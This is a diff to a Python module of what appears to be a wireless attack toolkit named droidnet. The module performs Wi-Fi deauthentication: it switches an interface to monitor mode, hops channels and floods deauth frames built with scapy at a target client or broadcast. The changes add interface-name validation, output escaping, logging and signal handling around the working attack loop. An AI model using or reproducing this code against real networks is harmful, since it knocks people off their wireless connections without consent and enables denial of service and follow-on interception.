@@ -27,7 +27,12 @@ import time
 
 from rich import print as rprint
 
+from droidnet.core.guard import terminating_signals
+from droidnet.core.logger import get_logger
+from droidnet.core.markup import esc
 from droidnet.platform.utils import check_root, resolve_command
+
+log = get_logger(__name__)
 
 # Non-overlapping 2.4 GHz channels (the most used). For a full hop
 # add 2-13, but it slows down effective injection significantly.
@@ -44,11 +49,17 @@ except (ImportError, OSError):
 BROADCAST = "ff:ff:ff:ff:ff:ff"
 
 _MAC_RE = re.compile(r"^([0-9A-Fa-f]{2}:){5}[0-9A-Fa-f]{2}$")
+_IFACE_RE = re.compile(r"^[A-Za-z0-9][A-Za-z0-9._-]{0,14}$")
 
 
 def _valid_mac(mac: str) -> bool:
     """True if *mac* is a well-formed colon-separated 48-bit MAC address."""
     return bool(_MAC_RE.match(mac))
+
+
+def _valid_iface(iface: str) -> bool:
+    """True if *iface* is a safe Linux network interface name (no path/flag chars)."""
+    return isinstance(iface, str) and bool(_IFACE_RE.fullmatch(iface))
 
 
 def _check_monitor_mode(iface: str) -> bool:
@@ -58,6 +69,8 @@ def _check_monitor_mode(iface: str) -> bool:
     Reads /sys/class/net/<iface>/type (803 = IEEE 802.11 monitor).
     More reliable than parsing iwconfig text output.
     """
+    if not _valid_iface(iface):
+        return False
     try:
         with open(f"/sys/class/net/{iface}/type") as fh:
             return fh.read().strip() == "803"
@@ -71,13 +84,14 @@ def _enable_monitor(iface: str) -> bool:
 
     Returns True if successful, False if the chip does not support it.
     """
-    rprint(f"[yellow][!][/yellow] Attempting to activate monitor mode on {iface}...")
+    rprint(f"[yellow][!][/yellow] Attempting to activate monitor mode on {esc(iface)}...")
     iw = resolve_command("iw") or "iw"
     try:
         subprocess.run(["ip", "link", "set", iface, "down"], capture_output=True, timeout=10, check=True)
         subprocess.run([iw, "dev", iface, "set", "type", "monitor"], capture_output=True, timeout=10, check=True)
         subprocess.run(["ip", "link", "set", iface, "up"], capture_output=True, timeout=10, check=True)
-    except (OSError, subprocess.SubprocessError):
+    except (OSError, subprocess.SubprocessError) as exc:
+        log.warning("monitor mode enable failed iface=%s: %s", iface, exc)
         return False
     time.sleep(1)
     return _check_monitor_mode(iface)
@@ -85,7 +99,7 @@ def _enable_monitor(iface: str) -> bool:
 
 def _disable_monitor(iface: str) -> None:
     """Restore *iface* to managed mode. Best-effort, swallows errors."""
-    rprint(f"[dim][·] Restoring {iface} to managed mode...[/dim]")
+    rprint(f"[dim][·] Restoring {esc(iface)} to managed mode...[/dim]")
     iw = resolve_command("iw") or "iw"
     for cmd in (["ip", "link", "set", iface, "down"],
                 [iw, "dev", iface, "set", "type", "managed"],
@@ -93,7 +107,8 @@ def _disable_monitor(iface: str) -> None:
         try:
             subprocess.run(cmd, capture_output=True, timeout=10, check=True)
         except (OSError, subprocess.SubprocessError) as exc:
-            rprint(f"[yellow]Interface restoration step failed: {exc}[/yellow]")
+            log.warning("monitor mode restore failed iface=%s cmd=%s: %s", iface, cmd, exc)
+            rprint(f"[yellow]Interface restoration step failed: {esc(exc)}[/yellow]")
 
 
 def _injection_supported(iface: str) -> bool | None:
@@ -209,18 +224,26 @@ def deauth_target(
                      performed in bg over 1/6/11.
     """
     if not _SCAPY_OK:
+        log.warning("deauth aborted: scapy unavailable")
         rprint("[red][✗] Scapy unavailable. Check installation and socket permissions.[/red]")
         return
 
     if not check_root():
+        log.warning("deauth refused: root required")
         rprint("[red][✗] Root required.[/red]")
         return
 
     if not _valid_mac(bssid):
-        rprint(f"[red][✗] Invalid BSSID: {bssid}[/red]")
+        log.warning("deauth rejected: invalid BSSID %r", bssid)
+        rprint(f"[red][✗] Invalid BSSID: {esc(bssid)}[/red]")
         return
     if target_mac != BROADCAST and not _valid_mac(target_mac):
-        rprint(f"[red][✗] Invalid target MAC: {target_mac}[/red]")
+        log.warning("deauth rejected: invalid target MAC %r", target_mac)
+        rprint(f"[red][✗] Invalid target MAC: {esc(target_mac)}[/red]")
+        return
+    if not _valid_iface(iface):
+        log.warning("deauth rejected: invalid interface %r", iface)
+        rprint(f"[red][✗] Invalid interface: {esc(iface)}[/red]")
         return
 
     if count < 0 or interval < 0 or (channel is not None and channel <= 0):
@@ -228,41 +251,57 @@ def deauth_target(
     we_enabled_monitor = False
     hopper: _ChannelHopper | None = None
     sent = 0
-    try:
-        if not _check_monitor_mode(iface):
-            # Restoration is required even if enabling fails halfway through.
-            we_enabled_monitor = True
-            if not _enable_monitor(iface):
-                rprint(f"[red]Could not enable monitor mode on {iface}.[/red]")
-                return
-        if _injection_supported(iface) is False:
-            rprint("[red]Injection test failed.[/red]")
-            return
-        if channel is not None:
-            if not _set_channel(iface, channel):
-                rprint(f"[yellow]Could not set channel {channel}; stopping.[/yellow]")
-                return
-        else:
-            hopper = _ChannelHopper(iface)
-            hopper.start()
-        frame = _build_deauth(target_mac, bssid)
-        rprint(f"[bold red]Deauth started on {iface}. Ctrl+C to stop.[/bold red]")
-        while count == 0 or sent < count:
-            # sendp(inter=) only spaces packets within a single call, so pace
-            # the per-frame sends here instead.
-            sendp(frame, iface=iface, verbose=False)
-            sent += 1
-            rprint(f"  [dim][→] Frames sent: {sent}[/dim]", end="\r")
-            time.sleep(interval)
-    except KeyboardInterrupt:
-        rprint(f"\n[bold yellow][!][/bold yellow] Stopped. {sent} frames total.")
-    finally:
+    started = False
+    with terminating_signals():
         try:
-            if hopper:
-                hopper.stop()
+            if not _check_monitor_mode(iface):
+                # Restoration is required even if enabling fails halfway through.
+                we_enabled_monitor = True
+                if not _enable_monitor(iface):
+                    log.warning("deauth aborted: could not enable monitor mode iface=%s", iface)
+                    rprint(f"[red]Could not enable monitor mode on {esc(iface)}.[/red]")
+                    return
+            if _injection_supported(iface) is False:
+                log.warning("deauth aborted: injection test failed iface=%s", iface)
+                rprint("[red]Injection test failed.[/red]")
+                return
+            if channel is not None:
+                if not _set_channel(iface, channel):
+                    log.warning("deauth aborted: could not set channel=%d iface=%s", channel, iface)
+                    rprint(f"[yellow]Could not set channel {channel}; stopping.[/yellow]")
+                    return
+            else:
+                hopper = _ChannelHopper(iface)
+                hopper.start()
+            frame = _build_deauth(target_mac, bssid)
+            started = True
+            log.info(
+                "deauth started target=%s bssid=%s iface=%s count=%d channel=%s",
+                target_mac, bssid, iface, count,
+                channel if channel is not None else "hop",
+            )
+            rprint(f"[bold red]Deauth started on {esc(iface)}. Ctrl+C to stop.[/bold red]")
+            while count == 0 or sent < count:
+                # sendp(inter=) only spaces packets within a single call, so pace
+                # the per-frame sends here instead.
+                sendp(frame, iface=iface, verbose=False)
+                sent += 1
+                rprint(f"  [dim][→] Frames sent: {sent}[/dim]", end="\r")
+                time.sleep(interval)
+        except KeyboardInterrupt:
+            rprint(f"\n[bold yellow][!][/bold yellow] Stopped. {sent} frames total.")
         finally:
-            if we_enabled_monitor:
-                _disable_monitor(iface)
+            try:
+                if hopper:
+                    hopper.stop()
+            finally:
+                if we_enabled_monitor:
+                    _disable_monitor(iface)
+                if started:
+                    log.info(
+                        "deauth stopped target=%s bssid=%s iface=%s sent=%d",
+                        target_mac, bssid, iface, sent,
+                    )
 
 
 if __name__ == "__main__":
